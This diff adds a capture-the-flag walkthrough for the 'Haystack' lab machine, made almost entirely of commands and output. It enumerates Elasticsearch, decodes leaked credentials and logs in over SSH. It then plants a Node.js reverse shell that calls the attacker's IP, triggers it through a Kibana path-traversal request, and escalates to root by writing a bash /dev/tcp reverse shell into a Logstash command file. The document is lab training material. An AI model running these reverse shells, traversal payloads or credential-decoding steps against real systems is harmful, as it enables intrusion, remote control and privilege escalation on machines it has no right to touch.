@@ -1,0 +1,139 @@
+---------
+Haystack
+---------
+
+sudo nmap 10.129.227.120 -sCVS -p- --min-rate 4000
+Starting Nmap 7.95 ( https://nmap.org ) at 2026-12-05 04:17 EST
+Nmap scan report for 10.129.227.120
+Host is up (0.014s latency).
+Not shown: 65495 filtered tcp ports (no-response), 37 filtered tcp ports (host-prohibited)
+PORT     STATE SERVICE VERSION
+22/tcp   open  ssh     OpenSSH 7.4 (protocol 2.0)
+| ssh-hostkey:
+|   2048 2a:8d:e2:92:8b:14:b6:3f:e4:2f:3a:47:43:23:8b:2b (RSA)
+|   256 e7:5a:3a:97:8e:8e:72:87:69:a3:0d:d1:00:bc:1f:09 (ECDSA)
+|_  256 01:d2:59:b2:66:0a:97:49:20:5f:1c:84:eb:81:ed:95 (ED25519)
+80/tcp   open  http    nginx 1.12.2
+|_http-server-header: nginx/1.12.2
+|_http-title: Site doesn't have a title (text/html).
+9200/tcp open  http    nginx 1.12.2
+|_http-server-header: nginx/1.12.2
+|_http-title: 502 Bad Gateway
+
+Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
+Nmap done: 1 IP address (1 host up) scanned in 44.80 seconds
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+echo 10.129.227.120 haystack.htb | sudo tee -a /etc/hosts
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+curl http://haystack.htb:9200/_cat/indices?v
+
+health status index   uuid                   pri rep docs.count docs.deleted store.size pri.store.size
+green  open   .kibana 6tjAYZrgQ5CwwR0g6VOoRg   1   0          1            0        4kb            4kb
+yellow open   quotes  ZG2D1IqkQNiNZmi2HRImnQ   5   1        253            0    262.7kb        262.7kb
+yellow open   bank    eSVpNfCfREyYoVigNWcrMw   5   1       1000            0    483.2kb        483.2kb
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+Tengo que guardar la clave para la maquina: dXNlcjogc2VjdXJpdHkg
+Esta clave no se puede perder, la guardo aca: cGFzczogc3BhbmlzaC5pcy5rZXk=
+---
+
+echo dXNlcjogc2VjdXJpdHkg | base64 -d
+user: security
+---
+
+echo cGFzczogc3BhbmlzaC5pcy5rZXk= | base64 -d
+pass: spanish.is.key
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+sshpass -p 'spanish.is.key' ssh security@haystack.htb
+
+[security@haystack ~]$ cat user.txt
+
+d106a1a9261c8ceecffa41f35ea4c84d
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+ss -ltnp
+
+State      Recv-Q Send-Q                                                Local Address:Port                                                               Peer Address:Port
+LISTEN     0      128                                                               *:80                                                                            *:*
+LISTEN     0      128                                                               *:9200                                                                          *:*
+LISTEN     0      128                                                               *:22                                                                            *:*
+LISTEN     0      128                                                       127.0.0.1:5601                                                                          *:*
+LISTEN     0      128                                                ::ffff:127.0.0.1:9000                                                                         :::*
+LISTEN     0      128                                                              :::80                                                                           :::*
+LISTEN     0      128                                                ::ffff:127.0.0.1:9300                                                                         :::*
+LISTEN     0      128                                                              :::22                                                                           :::*
+LISTEN     0      50                                                 ::ffff:127.0.0.1:9600                                                                         :::*
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+sshpass -p 'spanish.is.key' ssh -L 5601:127.0.0.1:5601 security@haystack.htb
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+nano shell.js
+
+(function (){
+    var net = require( "net" ),
+    cp = require( "child_process" ),
+    sh = cp.spawn( "/bin/sh", []);
+    var client = new net.Socket();
+    client.connect(1337,"10.10.14.39", function() {
+        client.pipe(sh.stdin);
+        sh.stdout.pipe(client);
+        sh.stderr.pipe(client);
+    });
+    return /a/; // Prevents the Node.js application form crashing
+})();
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+python3 -m http.server 8787
+
+Serving HTTP on 0.0.0.0 port 8787 (http://0.0.0.0:8787/) ...
+10.129.227.120 - - [05/Dec/2026 05:16:25] "GET /shell.js HTTP/1.1" 200 -
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+curl http://10.10.14.39:8787/shell.js > /tmp/shell.js
+  % Total    % Received % Xferd  Average Speed   Time    Time     Time  Current
+                                 Dload  Upload   Total   Spent    Left  Speed
+100   376  100   376    0     0  17779      0 --:--:-- --:--:-- --:--:-- 19789
+[security@haystack ~]$ cat /tmp/shell.js
+(function (){
+    var net = require("net"),
+    cp = require("child_process"),
+    sh = cp.spawn( "/bin/sh", []);
+    var client = new net.Socket();
+    client.connect(1337,"10.10.14.39", function() {
+        client.pipe(sh.stdin);
+        sh.stdout.pipe(client);
+        sh.stderr.pipe(client);
+    });
+    return /a/; // Prevents the Node.js application form crashing
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+nc -lvnp 1337
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+curl 'http://localhost:5601/api/console/api_server?apis=../../../../../../../../../tmp/shell.js'
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+Listening on 0.0.0.0 1337
+Connection received on 10.129.227.120 36818
+
+whoami
+kibana
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
+
+python -c "import pty;pty.spawn('/bin/bash')"
+---
+
+nc -lvnp 4444
+---
+
+echo 'Ejecutar comando: bash -c "bash -i >& /dev/tcp/10.10.14.39/4444 0>&1"' > /opt/kibana/logstash_exec
+---
+
+root@haystack /]# cat /root/root.txt
+
+cat /root/root.txt
+96625b39c3aa2c975e7c51efb3ae394f
+------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------
